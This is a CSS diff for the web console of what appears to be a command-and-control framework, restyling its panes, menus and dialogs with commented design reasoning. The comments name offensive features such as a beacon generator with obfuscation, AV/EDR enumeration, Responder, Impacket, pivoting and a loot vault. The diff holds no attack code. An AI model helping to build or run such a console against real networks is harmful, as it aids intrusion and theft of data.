@@ -4972,8 +4972,49 @@ _OPERATOR_HTML = r"""<!DOCTYPE html>
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
 :root{
-  --bg:#070910;--surface:rgba(10,14,22,0.94);--surface2:rgba(15,20,30,0.88);
+  --bg:#070910;
+  /* The surfaces are glass, not paint. Until 2026-12-01 --surface was
+     rgba(10,14,22,0.94) -- 94% opaque -- so the wallpaper underneath was
+     loaded, scaled and then covered everywhere except the 8px gutter
+     around the operator-shell card. Three tones, by what they carry:
+       --surface   a pane the eye passes over: header, sidebar, agent
+                   header, toasts, dropdown panels, the shell card
+       --surface2  something raised above a pane: a menu, a pill, a row
+       --sunken    something READ: the terminal, a code block, a log.
+                   The darkest of the three on purpose -- this is the one
+                   that has to win against a photograph of fur.
+     --glass is the blur itself, declared once so no pane blurs
+     differently from its neighbour, and --glass-strong is for the
+     overlay scrims, which sit over the whole page at once. Both are
+     always written with -webkit-backdrop-filter beside them: the
+     browser floor is Safari 14.1, where the unprefixed property does
+     nothing. */
+  --surface:rgba(11,15,23,0.58);--surface2:rgba(19,25,36,0.72);
+  --sunken:rgba(4,6,11,0.72);
+  /* A fourth tone, for what FLOATS above a pane: menus, dropdowns, the
+     map's host card. It is nearly opaque, and that is not a lapse in the
+     glass. An element with a backdrop-filter is a *backdrop root*: a
+     descendant's own backdrop-filter then samples only what is painted
+     behind it inside that root, which for a menu hanging below its bar is
+     nothing at all. Measured in the browser on 2026-12-01: the action
+     group menu, translucent at --surface2 inside the blurred action bar,
+     had the terminal's `uname -a` output running straight through its
+     rows. So a floating surface carries its own opacity, and keeps the
+     border, radius and shadow that say it is above and not behind. */
+  --raised:rgba(13,17,26,0.97);
+  --glass:saturate(135%) blur(16px);
+  --glass-strong:saturate(120%) blur(26px);
+  --hair:rgba(255,255,255,0.07);
   --red:#ff1a1a;--red-dim:#991111;--red-glow:rgba(255,26,26,0.4);
+  /* The second accent, and where it comes from. The raccoon in the
+     artwork wears a beret, and the beret is olive: sampled over
+     static/logo.gif and static/wallpaper.jpg, its dominant tone is
+     #4a5a40, which is hsl(98,15%,32%). That tone cannot carry 11px text
+     on glass, so --olive is the same hue lifted to hsl(95,30%,55%), and
+     --olive-deep is the measurement itself, kept for fills. One job in
+     this page: the agent action groups and what they open. */
+  --olive:#87af6a;--olive-dim:#536f3e;--olive-deep:#4a5a40;
+  --olive-glow:rgba(135,175,106,0.32);
   --green:#33ff33;--green-dim:#1a8c1a;--yellow:#ffcc00;--orange:#ff6600;
   --text:#d0d4dc;--text2:#6b7080;--border:rgba(255,26,26,0.15);
   --mono:'Cascadia Code','Fira Code','JetBrains Mono','Courier New',monospace;
@@ -5003,15 +5044,37 @@ body{
 }
 body::after{
   content:'';position:fixed;inset:0;
-  background:linear-gradient(180deg,rgba(7,9,16,0.35) 0%,rgba(7,9,16,0.55) 100%);
+  /* The panes are translucent now, so the darkening they used to do for
+     themselves happens once, here, underneath all of them. Measured in
+     the browser against the terminal's own glass, which is the hardest
+     surface on the page to read: 0.35->0.55 left `ls -la` output sitting
+     on fur. */
+  background:linear-gradient(180deg,rgba(7,9,16,0.58) 0%,rgba(7,9,16,0.80) 100%);
   pointer-events:none;z-index:0;
 }
 #app{position:relative;z-index:1;display:flex;flex-direction:column;height:100vh}
+
+/* The icons.
+   One inline <svg> sprite at the top of <body> holds a <symbol> per
+   drawing; every site references it with <use href="#i-NAME">, so the
+   static markup and the markup the script builds share one copy of each
+   path. They are drawn in this repository -- 24x24, 1.6 stroke, round
+   caps and joins -- and they take `currentColor`, which is the whole
+   reason they replaced the emoji: an emoji is painted by the host's
+   emoji font in whatever colour that font chose, so the page's red and
+   its 11px type had no say over 150 glyphs. */
+#icon-sprite{position:absolute;width:0;height:0;overflow:hidden}
+.ico{
+  width:1em;height:1em;flex:none;vertical-align:-0.14em;
+  stroke:currentColor;fill:none;overflow:visible;
+}
+.ico-lg{width:1.35em;height:1.35em}
 
 /* Header */
 header{
   display:flex;align-items:center;gap:14px;padding:10px 20px;
   background:var(--surface);border-bottom:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   box-shadow:0 2px 20px rgba(255,26,26,0.08);
 }
 /* object-fit is the part that matters, and it must be `contain`. The
@@ -5036,6 +5099,7 @@ header .info{font-size:11px;color:var(--text2)}
 /* Sidebar */
 .sidebar{
   width:260px;min-width:200px;background:var(--surface);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   border-right:1px solid var(--border);display:flex;flex-direction:column;
 }
 .sidebar h2{
@@ -5048,7 +5112,10 @@ header .info{font-size:11px;color:var(--text2)}
   border:1px solid transparent;transition:all 0.15s;
 }
 .agent-card:hover{background:var(--surface2);border-color:var(--border)}
-.agent-card.active{background:rgba(255,26,26,0.08);border-color:var(--red-dim)}
+.agent-card.active{
+  background:rgba(255,26,26,0.10);border-color:var(--red-dim);
+  box-shadow:inset 2px 0 0 var(--red);
+}
 .agent-card .name{font-size:13px;font-weight:600;color:var(--text)}
 .agent-card .meta{font-size:11px;color:var(--text2);margin-top:2px}
 .agent-card .dot{
@@ -5062,6 +5129,7 @@ header .info{font-size:11px;color:var(--text2)}
 .content{flex:1;display:flex;flex-direction:column;overflow:hidden}
 .agent-header{
   padding:12px 20px;background:var(--surface);border-bottom:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   display:flex;align-items:center;gap:16px;
 }
 .agent-header .agent-name{font-size:15px;font-weight:700;color:var(--red)}
@@ -5077,7 +5145,8 @@ header .info{font-size:11px;color:var(--text2)}
 .terminal-left{flex:1;display:flex;flex-direction:column;overflow:hidden;min-width:200px}
 .terminal{
   flex:1;overflow-y:auto;padding:12px 16px;
-  background:rgba(0,0,0,0.6);border-radius:8px;border:1px solid var(--border);
+  background:var(--sunken);border-radius:8px;border:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   font-family:var(--mono);font-size:13px;line-height:1.6;
 }
 .terminal::-webkit-scrollbar{width:6px}
@@ -5112,7 +5181,8 @@ header .info{font-size:11px;color:var(--text2)}
 .side-panel.open{display:flex}
 .side-panel-header{
   display:flex;align-items:center;padding:8px 12px;gap:8px;
-  background:rgba(0,0,0,0.4);border-bottom:1px solid var(--border);
+  background:var(--surface2);border-bottom:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   border-radius:8px 8px 0 0;
 }
 .side-panel-header .title{
@@ -5126,7 +5196,8 @@ header .info{font-size:11px;color:var(--text2)}
 .side-panel-header button:hover{color:var(--red);background:rgba(255,26,26,0.1)}
 .side-panel-body{
   flex:1;overflow-y:auto;padding:12px 16px;min-height:0;
-  background:rgba(0,0,0,0.6);border-radius:0 0 8px 8px;border:1px solid var(--border);
+  background:var(--sunken);border-radius:0 0 8px 8px;border:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   border-top:none;font-family:var(--mono);font-size:13px;line-height:1.6;
 }
 .side-panel-body.pivot-layout{display:flex;flex-direction:column;overflow:hidden}
@@ -5139,7 +5210,8 @@ header .info{font-size:11px;color:var(--text2)}
 }
 .input-bar .prompt{color:var(--red);font-family:var(--mono);font-size:14px;font-weight:700;white-space:nowrap}
 .input-bar input{
-  flex:1;background:rgba(0,0,0,0.5);border:1px solid var(--border);
+  flex:1;background:var(--sunken);border:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   border-radius:6px;padding:10px 14px;color:var(--text);
   font-family:var(--mono);font-size:13px;outline:none;
 }
@@ -5161,7 +5233,8 @@ header .info{font-size:11px;color:var(--text2)}
 /* Autocomplete dropdown */
 .ac-dropdown{
   position:absolute;bottom:100%;left:0;right:80px;
-  background:var(--surface);border:1px solid var(--border);border-radius:6px;
+  background:var(--raised);border:1px solid var(--border);border-radius:6px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   max-height:200px;overflow-y:auto;display:none;z-index:10;
   box-shadow:0 -4px 20px rgba(0,0,0,0.5);
 }
@@ -5173,18 +5246,82 @@ header .info{font-size:11px;color:var(--text2)}
 .ac-item:hover,.ac-item.selected{background:rgba(255,26,26,0.12);color:var(--red)}
 .ac-item .hint{color:var(--text2);font-size:11px;margin-left:auto}
 
-/* Toolbar */
+/* Action bar.
+   Still `.toolbar`, still the first child of `.terminal-wrap`, because
+   static/agent.js appends its own button to this element and inserts
+   its stream directly after it (static/agent.js:245,:667) -- a re-skin
+   that moves the box another file reaches into is not a re-skin. (That
+   button's label is not written here on purpose: test_c2_agent_gui
+   forbids this file from naming it, so a missing agent.js costs only
+   that button.)
+   What changed is what it holds: the sixteen flat buttons that wrapped to
+   two lines at 1440px are four groups, and the group that is open says so
+   with the olive accent. */
 .toolbar{
   display:flex;gap:6px;padding:8px 12px;flex-wrap:wrap;
-  background:rgba(0,0,0,0.6);border-radius:8px;border:1px solid var(--border);
+  position:relative;z-index:30;
+  background:var(--surface);border-radius:8px;border:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
 }
-.toolbar button{
-  padding:6px 14px;background:rgba(255,255,255,0.04);color:var(--text);border:1px solid rgba(255,255,255,0.08);
+/* Direct children only. The group menus and the Impacket menu are
+   appended INTO this bar, so a descendant selector styled their rows as
+   toolbar buttons -- which is how `.act-item`'s own rule came to lose: one
+   class against a class and a type. */
+.toolbar > button{
+  padding:6px 14px;background:var(--surface2);color:var(--text);border:1px solid var(--hair);
   border-radius:5px;font-size:12px;cursor:pointer;font-family:var(--sans);transition:all 0.15s;
-  display:flex;align-items:center;gap:5px;backdrop-filter:blur(4px);
+  display:flex;align-items:center;gap:5px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
 }
-.toolbar button:hover{background:rgba(255,26,26,0.15);border-color:var(--red-dim);color:var(--red)}
-.toolbar button .ico{font-size:14px}
+.toolbar > button:hover{background:rgba(255,26,26,0.15);border-color:var(--red-dim);color:var(--red)}
+.toolbar > button .ico{font-size:14px}
+/* A group button, and the one that is open. The chevron turns rather than
+   being swapped, so the open state needs no second icon. */
+.act-group{letter-spacing:0.01em}
+.act-group .act-caret{
+  width:0.7em;height:0.7em;margin-left:2px;color:var(--text2);
+  transition:transform 0.15s,color 0.15s;
+}
+.toolbar > button.act-group:hover{
+  background:var(--olive-glow);border-color:var(--olive-dim);color:var(--olive);
+}
+.toolbar > button.act-group.open{
+  background:var(--olive-glow);border-color:var(--olive);color:var(--olive);
+}
+.act-group.open .act-caret{transform:rotate(90deg);color:var(--olive)}
+.act-menu{
+  position:absolute;top:calc(100% + 6px);left:6px;z-index:120;
+  min-width:296px;max-width:360px;
+  background:var(--raised);border:1px solid var(--olive-dim);border-radius:8px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
+  box-shadow:0 12px 36px rgba(0,0,0,0.6);padding:6px 0;overflow:hidden;
+}
+.act-menu-head{
+  display:flex;align-items:center;gap:7px;padding:6px 13px 8px;
+  font-size:10px;font-weight:700;text-transform:uppercase;letter-spacing:0.09em;
+  color:var(--olive);border-bottom:1px solid var(--hair);margin-bottom:4px;
+}
+.act-item{
+  display:flex;align-items:flex-start;gap:10px;width:100%;
+  padding:7px 13px;background:none;border:none;cursor:pointer;text-align:left;
+  color:var(--text);font-family:var(--sans);transition:background 0.1s;
+}
+.act-item:hover,.act-item:focus{background:var(--olive-glow);outline:none}
+.act-item .ico{font-size:15px;color:var(--olive);margin-top:1px}
+.act-item:hover .ico{color:var(--olive)}
+.act-text{flex:1;min-width:0}
+.act-label{display:block;font-size:12px;font-weight:600;color:var(--text)}
+.act-item:hover .act-label{color:var(--olive)}
+/* The subtitle is the whole reason this is a menu and not a row of
+   buttons: sixteen labels said what a thing was called and never what it
+   did. */
+.act-sub{display:block;font-size:10px;color:var(--text2);margin-top:1px;line-height:1.4}
+.act-key{
+  flex:none;margin-top:1px;padding:1px 6px;border-radius:4px;
+  border:1px solid var(--hair);background:rgba(255,255,255,0.04);
+  font-family:var(--mono);font-size:9px;color:var(--text2);white-space:nowrap;
+}
+.act-item:hover .act-key{border-color:var(--olive-dim);color:var(--olive)}
 
 /* File browser */
 .filebrowser{display:flex;gap:0;height:100%;min-height:0}
@@ -5201,7 +5338,7 @@ header .info{font-size:11px;color:var(--text2)}
 }
 .fb-tree-node:hover{background:rgba(255,26,26,0.08);color:var(--text)}
 .fb-tree-node.active{background:rgba(255,26,26,0.15);color:var(--red)}
-.fb-tree-node .t-ico{flex-shrink:0;font-size:12px;width:16px;text-align:center}
+.fb-tree-node .t-ico{flex-shrink:0;font-size:12px;display:inline-flex;align-items:center}
 .fb-tree-node .t-name{overflow:hidden;text-overflow:ellipsis}
 .fb-tree-children{padding-left:12px}
 .fb-main{flex:1;display:flex;flex-direction:column;min-width:0;min-height:0}
@@ -5223,7 +5360,7 @@ header .info{font-size:11px;color:var(--text2)}
 }
 .fb-entry:hover{background:rgba(255,26,26,0.06)}
 .fb-entry.selected{background:rgba(255,26,26,0.12)}
-.fb-entry .ico{width:18px;text-align:center;font-size:14px;flex-shrink:0}
+.fb-entry .ico{font-size:14px}
 .fb-entry.dir .name{color:var(--red)}
 .fb-entry.file .name{color:var(--text)}
 .fb-entry .name{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
@@ -5251,10 +5388,10 @@ header .info{font-size:11px;color:var(--text2)}
 .fb-detail{
   flex-shrink:0;border-top:1px solid var(--border);padding:10px 12px;
   font-family:var(--mono);font-size:11px;max-height:180px;overflow-y:auto;
-  background:rgba(0,0,0,0.3);
+  background:var(--sunken);
 }
 .fb-detail .fd-header{display:flex;align-items:center;gap:8px;margin-bottom:8px}
-.fb-detail .fd-header .fd-ico{font-size:20px}
+.fb-detail .fd-header .fd-ico{font-size:19px;color:var(--text2);display:inline-flex;align-items:center}
 .fb-detail .fd-header .fd-name{font-weight:700;font-size:13px;color:#fff;flex:1;word-break:break-all}
 .fb-detail .fd-grid{display:grid;grid-template-columns:80px 1fr;gap:2px 10px}
 .fb-detail .fd-lbl{color:var(--text2);text-align:right}
@@ -5263,9 +5400,9 @@ header .info{font-size:11px;color:var(--text2)}
 .fb-detail .fd-val.warn{color:var(--orange)}
 .fd-actions{display:flex;gap:6px;margin-top:10px;flex-wrap:wrap}
 .fd-btn{
-  padding:4px 10px;border:1px solid var(--border);border-radius:4px;
-  background:var(--bg2);color:var(--text);font-size:11px;cursor:pointer;
-  display:flex;align-items:center;gap:4px;transition:all 0.15s;
+  padding:4px 10px;border:1px solid var(--hair);border-radius:5px;
+  background:var(--surface2);color:var(--text);font-size:11px;cursor:pointer;
+  display:flex;align-items:center;gap:5px;transition:all 0.15s;
 }
 .fd-btn:hover{background:var(--bg3);border-color:var(--text2)}
 .fd-btn.dl{border-color:var(--green-dim);color:var(--green)}
@@ -5275,33 +5412,58 @@ header .info{font-size:11px;color:var(--text2)}
 .fd-btn.up{border-color:var(--blue-dim,var(--blue));color:var(--blue,#42a5f5)}
 .fd-btn.up:hover{background:rgba(66,165,245,0.1)}
 .loot-overlay{
-  position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(0,0,0,0.6);
+  position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(4,6,11,0.62);
+  backdrop-filter:var(--glass-strong);-webkit-backdrop-filter:var(--glass-strong);
   z-index:9999;display:flex;align-items:center;justify-content:center;
 }
+/* The dialog body every overlay in this page borrows -- AV/EDR, RDP/VNC,
+   RelayKing, Responder, the beacon generator, listeners, the tunnel and
+   the loot vault all render into one of these. So this rule is the glass
+   vocabulary for all of them at once, and the three that have their own
+   shells (.c2pe-panel, .c2pe-lib-panel, .burp-panel) repeat it rather
+   than inventing a second one. */
 .loot-panel{
-  background:var(--bg);border:1px solid var(--border);border-radius:8px;
+  background:var(--surface);border:1px solid var(--border);border-radius:10px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
+  box-shadow:0 18px 54px rgba(0,0,0,0.62);
   padding:20px;min-width:400px;max-width:600px;max-height:70vh;overflow-y:auto;
   position:relative;
 }
-.loot-panel h2{margin:0 0 12px;font-size:16px;color:var(--text)}
-.loot-close{position:absolute;top:12px;right:12px;background:none;border:none;color:var(--text2);cursor:pointer;font-size:16px}
+.loot-panel h2{
+  margin:0 0 14px;font-size:14px;color:var(--text);font-weight:700;
+  letter-spacing:0.02em;
+  display:flex;align-items:center;gap:9px;padding-bottom:10px;
+  border-bottom:1px solid var(--hair);
+}
+.loot-panel h2 .ico{font-size:17px;color:var(--red)}
+.loot-close{
+  position:absolute;top:12px;right:12px;background:none;border:1px solid transparent;
+  color:var(--text2);cursor:pointer;font-size:14px;line-height:1;border-radius:5px;
+  padding:4px 6px;transition:all 0.15s;
+}
+.loot-close:hover{color:var(--red);border-color:var(--red-dim);background:rgba(255,26,26,0.1)}
 .loot-loading,.loot-empty{color:var(--text2);font-size:13px}
 .loot-list{display:flex;flex-direction:column;gap:4px}
 .loot-item{
-  display:flex;align-items:center;gap:10px;padding:8px;border-radius:4px;
-  background:var(--bg2);
+  display:flex;align-items:center;gap:10px;padding:8px;border-radius:5px;
+  background:var(--bg2);border:1px solid transparent;
 }
-.loot-item:hover{background:var(--bg3)}
-.loot-ico{font-size:18px}
+.loot-item:hover{background:var(--bg3);border-color:var(--hair)}
+.loot-ico{font-size:17px;color:var(--text2)}
 .loot-info{flex:1;min-width:0}
 .loot-name{display:block;color:var(--green);font-size:12px;text-decoration:none;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
 .loot-name:hover{text-decoration:underline}
 .loot-meta{font-size:10px;color:var(--text2)}
-.loot-dl{color:var(--green);text-decoration:none;font-size:16px;padding:4px}
-.loot-dl:hover{color:var(--text)}
+.loot-dl{
+  color:var(--green);text-decoration:none;font-size:14px;padding:4px 7px;
+  background:none;border:1px solid transparent;border-radius:5px;cursor:pointer;
+  display:inline-flex;align-items:center;transition:all 0.15s;
+}
+.loot-dl:hover{color:var(--text);border-color:var(--green-dim);background:rgba(51,255,51,0.08)}
 .loot-panel.panel-wide{max-width:900px}
 .pcard{
-  border:1px solid var(--border);background:var(--surface);border-radius:6px;
+  border:1px solid var(--border);background:var(--surface2);border-radius:7px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   padding:11px;margin-bottom:8px;overflow-wrap:anywhere;
 }
 .pcard-head{
@@ -5342,7 +5504,7 @@ header .info{font-size:11px;color:var(--text2)}
 .pcard-hint{margin:8px 0 3px;font-size:11px;color:var(--text2)}
 .pcard-cmd{
   display:block;margin:0;padding:6px 8px;border-radius:4px;
-  background:rgba(0,0,0,0.4);border:1px solid var(--border);
+  background:var(--sunken);border:1px solid var(--border);
   font-family:var(--mono);font-size:11px;color:var(--text);
   overflow-x:auto;white-space:pre;
 }
@@ -5370,13 +5532,18 @@ header .info{font-size:11px;color:var(--text2)}
   display:flex;align-items:flex-start;gap:10px;
   padding:12px 16px;border-radius:8px;
   background:var(--surface);border:1px solid var(--border);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   box-shadow:0 4px 24px rgba(0,0,0,0.5);
   font-size:12px;color:var(--text);
   animation:toast-in 0.3s ease-out;
   transition:opacity 0.3s,transform 0.3s;
 }
 .toast.fade-out{opacity:0;transform:translateX(40px)}
-.toast .t-icon{font-size:18px;flex-shrink:0;line-height:1}
+.toast .t-icon{font-size:17px;flex-shrink:0;line-height:1;margin-top:1px;color:var(--text2)}
+.toast.t-success .t-icon{color:var(--green)}
+.toast.t-warning .t-icon{color:var(--orange)}
+.toast.t-error .t-icon{color:#ff6666}
+.toast.t-info .t-icon{color:var(--red)}
 .toast .t-body{flex:1;min-width:0}
 .toast .t-title{font-weight:700;font-size:12px;margin-bottom:2px}
 .toast .t-msg{color:var(--text2);font-size:11px;word-break:break-word}
@@ -5392,10 +5559,14 @@ header .info{font-size:11px;color:var(--text2)}
 
 /* Topbar icon buttons */
 .topbar-ico-btn{
-  background:none;border:none;cursor:pointer;font-size:18px;
-  color:var(--text2);transition:color 0.15s;padding:4px;margin-left:8px;
+  display:inline-flex;align-items:center;justify-content:center;
+  background:rgba(255,255,255,0.03);border:1px solid var(--hair);cursor:pointer;
+  font-size:16px;line-height:1;color:var(--text2);padding:6px;margin-left:6px;
+  border-radius:6px;transition:all 0.15s;
 }
-.topbar-ico-btn:hover{color:var(--text)}
+.topbar-ico-btn:hover{
+  color:var(--red);border-color:var(--red-dim);background:rgba(255,26,26,0.1);
+}
 
 /* The Operator Shell's glyph.
    Every other button in this bar is a colour emoji. This one was two bare
@@ -5434,6 +5605,7 @@ header .info{font-size:11px;color:var(--text2)}
 .opshell-card{
   flex:1;display:flex;flex-direction:column;overflow:hidden;margin:8px;
   background:var(--surface);border:1px solid var(--border);border-radius:8px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   box-shadow:0 8px 32px rgba(0,0,0,0.6);
 }
 .opshell-chrome{
@@ -5506,7 +5678,7 @@ header .info{font-size:11px;color:var(--text2)}
    flex:1 takes what the strip and the footnote leave, display:flex hands it
    to the host's flex:1. Its 8px padding and 1px border are what the
    measured 154x49 at 1440x900 already paid for. */
-.opshell-screen{flex:1;min-height:0;display:flex;padding:8px;border:1px solid var(--border);border-radius:6px;background:rgba(0,0,0,0.6);margin-bottom:8px}
+.opshell-screen{flex:1;min-height:0;display:flex;padding:8px;border:1px solid var(--border);border-radius:6px;background:var(--sunken);margin-bottom:8px}
 #opshell-term{flex:1;min-height:72px;overflow:hidden}
 /* The body's scrollbar is the house's. The terminal's own stays the
    vendored grey, because its stylesheet is hash-pinned (static/VENDOR.md). */
@@ -5573,10 +5745,12 @@ header .info{font-size:11px;color:var(--text2)}
 /* Notification bell */
 .bell-wrap{position:relative;margin-left:8px}
 .bell-btn{
-  background:none;border:none;cursor:pointer;font-size:18px;
-  color:var(--text2);transition:color 0.15s;padding:4px;position:relative;
+  display:inline-flex;align-items:center;justify-content:center;
+  background:rgba(255,255,255,0.03);border:1px solid var(--hair);cursor:pointer;
+  font-size:16px;line-height:1;color:var(--text2);padding:6px;position:relative;
+  border-radius:6px;transition:all 0.15s;
 }
-.bell-btn:hover{color:var(--text)}
+.bell-btn:hover{color:var(--red);border-color:var(--red-dim);background:rgba(255,26,26,0.1)}
 .bell-badge{
   position:absolute;top:0;right:0;min-width:15px;height:15px;
   background:var(--red);color:#fff;font-size:9px;font-weight:700;
@@ -5586,7 +5760,8 @@ header .info{font-size:11px;color:var(--text2)}
 .bell-badge:empty,.bell-badge[data-count="0"]{display:none}
 .notif-panel{
   position:absolute;top:calc(100% + 8px);right:0;width:360px;max-height:480px;
-  background:var(--surface);border:1px solid var(--border);border-radius:8px;
+  background:var(--raised);border:1px solid var(--border);border-radius:8px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   box-shadow:0 8px 32px rgba(0,0,0,0.6);display:none;z-index:200;
   flex-direction:column;overflow:hidden;
 }
@@ -5610,7 +5785,11 @@ header .info{font-size:11px;color:var(--text2)}
 }
 .notif-item:hover{background:rgba(255,26,26,0.04)}
 .notif-item.unread{background:rgba(255,26,26,0.06)}
-.notif-item .ni-icon{font-size:16px;flex-shrink:0;margin-top:1px}
+.notif-item .ni-icon{font-size:15px;flex-shrink:0;margin-top:2px;color:var(--text2)}
+.notif-item.t-success .ni-icon{color:var(--green)}
+.notif-item.t-warning .ni-icon{color:var(--orange)}
+.notif-item.t-error .ni-icon{color:#ff6666}
+.notif-item.t-info .ni-icon{color:var(--red)}
 .notif-item .ni-body{flex:1;min-width:0}
 .notif-item .ni-title{font-size:12px;font-weight:600;color:var(--text)}
 .notif-item .ni-msg{font-size:11px;color:var(--text2);margin-top:1px;word-break:break-word}
@@ -5624,13 +5803,18 @@ header .info{font-size:11px;color:var(--text2)}
 /* Settings gear */
 .gear-wrap{position:relative;margin-left:4px}
 .gear-btn{
-  background:none;border:none;cursor:pointer;font-size:17px;
-  color:var(--text2);transition:color 0.15s,transform 0.3s;padding:4px;
+  display:inline-flex;align-items:center;justify-content:center;
+  background:rgba(255,255,255,0.03);border:1px solid var(--hair);cursor:pointer;
+  font-size:16px;line-height:1;color:var(--text2);padding:6px;border-radius:6px;
+  transition:color 0.15s,border-color 0.15s,background 0.15s;
 }
-.gear-btn:hover{color:var(--text);transform:rotate(45deg)}
+.gear-btn:hover{color:var(--red);border-color:var(--red-dim);background:rgba(255,26,26,0.1)}
+.gear-btn .ico{transition:transform 0.3s}
+.gear-btn:hover .ico{transform:rotate(45deg)}
 .settings-panel{
   position:absolute;top:calc(100% + 8px);right:0;width:400px;
-  background:var(--surface);border:1px solid var(--border);border-radius:8px;
+  background:var(--raised);border:1px solid var(--border);border-radius:8px;
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   box-shadow:0 8px 32px rgba(0,0,0,0.6);display:none;z-index:200;
   flex-direction:column;overflow:hidden;
 }
@@ -5639,7 +5823,8 @@ header .info{font-size:11px;color:var(--text2)}
   display:flex;align-items:center;padding:10px 14px;
   border-bottom:1px solid var(--border);
 }
-.settings-header span{flex:1;font-size:12px;font-weight:700;color:var(--text);text-transform:uppercase;letter-spacing:0.05em}
+.settings-header span{flex:1;font-size:12px;font-weight:700;color:var(--text);text-transform:uppercase;letter-spacing:0.05em;display:flex;align-items:center;gap:8px}
+.settings-header .ico{font-size:15px;color:var(--red)}
 .settings-header button{
   background:none;border:none;color:var(--text2);cursor:pointer;font-size:14px;
   padding:3px 8px;border-radius:4px;
@@ -5653,6 +5838,7 @@ header .info{font-size:11px;color:var(--text2)}
   font-size:11px;font-weight:700;color:var(--red);text-transform:uppercase;
   letter-spacing:0.06em;margin-bottom:8px;padding-bottom:4px;
   border-bottom:1px solid var(--border);
+  display:flex;align-items:center;gap:7px;
 }
 .cfg-row{
   display:flex;align-items:center;padding:5px 0;gap:10px;font-size:12px;
@@ -5688,8 +5874,9 @@ header .info{font-size:11px;color:var(--text2)}
   display:flex;gap:6px;margin-bottom:8px;flex-wrap:wrap;flex-shrink:0;position:relative;
 }
 .pivot-controls button{
-  padding:5px 12px;background:rgba(255,255,255,0.04);color:var(--text);border:1px solid var(--border);
-  border-radius:4px;font-size:11px;cursor:pointer;font-family:var(--sans);transition:all 0.15s;
+  padding:5px 12px;background:var(--surface2);color:var(--text);border:1px solid var(--border);
+  border-radius:5px;font-size:11px;cursor:pointer;font-family:var(--sans);transition:all 0.15s;
+  display:inline-flex;align-items:center;gap:6px;
 }
 .pivot-controls button:hover{background:rgba(255,26,26,0.15);border-color:var(--red-dim);color:var(--red)}
 .pivot-legend{
@@ -5699,7 +5886,8 @@ header .info{font-size:11px;color:var(--text2)}
 .pivot-legend .dot{width:10px;height:10px;border-radius:50%;display:inline-block}
 .pivot-tooltip{
   position:absolute;z-index:300;
-  background:rgba(8,12,20,0.95);border:1px solid rgba(85,136,204,0.4);
+  background:var(--raised);border:1px solid rgba(85,136,204,0.4);
+  backdrop-filter:var(--glass);-webkit-backdrop-filter:var(--glass);
   border-radius:8px;padding:0;min-width:260px;max-width:360px;
   box-shadow:0 8px 32px rgba(0,0,0,0.7),0 0 20px rgba(85,136,204,0.1);
   font-family:var(--mono);font-size:12px;color:var(--text);
@@ -5745,7 +5933,7 @@ header .info{font-size:11px;color:var(--text2)}
 /* Log viewer */
 .log-controls{display:flex;gap:6px;margin-bottom:8px;flex-wrap:wrap;flex-shrink:0}
 .log-controls button,.log-controls select{
-  padding:4px 10px;background:rgba(255,255,255,0.04);color:var(--text);
+  padding:4px 10px;background:var(--surface2);color:var(--text);
   border:1px solid var(--border);border-radius:4px;font-size:11px;cursor:pointer;
   font-family:var(--sans);transition:all 0.15s;
 }
@@ -5775,40 +5963,61 @@ header .info{font-size:11px;color:var(--text2)}
 /* AV enum dialog */
 .avenum-form{display:flex;flex-direction:column;gap:8px}
 .avenum-form label{display:flex;flex-direction:column;gap:2px;font-size:11px;color:var(--text2)}
-.avenum-form input[type="text"],.avenum-form input[type="password"],.avenum-form input:not([type]){
-  padding:6px 8px;background:var(--bg2);color:var(--text);
-  border:1px solid var(--border);border-radius:4px;font-size:12px;
+/* Every field in a dialog, not three of the input types.
+   The old selector list named text, password and a bare input -- so the
+   generator's `type="number"` interval and jitter and its `<select>` proxy
+   mode kept the browser's WHITE boxes, which is visible in
+   docs/screenshots/02_beacon_generator.png from before this round: four
+   white fields in a black panel. The checkbox and the radio keep the
+   browser's own control (accent-color is set where it matters) and are
+   excluded, as is the obfuscation-layers range: given a background and a
+   padding it drew its remainder white, which the same figure shows dark. */
+.avenum-form input:not([type="checkbox"]):not([type="radio"]):not([type="range"]),
+.avenum-form select,
+.avenum-form textarea{
+  padding:6px 8px;background:var(--sunken);color:var(--text);
+  border:1px solid var(--border);border-radius:5px;font-size:12px;
+  font-family:var(--mono);
 }
-.avenum-form input:focus{border-color:var(--red-dim);outline:none}
+.avenum-form input:focus,.avenum-form select:focus,.avenum-form textarea:focus{
+  border-color:var(--red-dim);outline:none;
+}
 .ave-check{flex-direction:row !important;align-items:center;gap:6px !important}
 .ave-check input{width:auto}
 .ave-run{
-  margin-top:4px;padding:8px 16px;background:var(--red-dim);color:var(--red);
-  border:1px solid var(--red-dim);border-radius:4px;cursor:pointer;font-weight:700;font-size:12px;
+  margin-top:4px;padding:8px 16px;background:rgba(255,26,26,0.14);color:var(--red);
+  border:1px solid var(--red-dim);border-radius:5px;cursor:pointer;font-weight:700;font-size:12px;
+  display:inline-flex;align-items:center;gap:7px;transition:all 0.15s;
 }
 .ave-run:hover{background:rgba(255,26,26,0.2)}
 
 /* NXC scan menu */
 .nxc-menu{
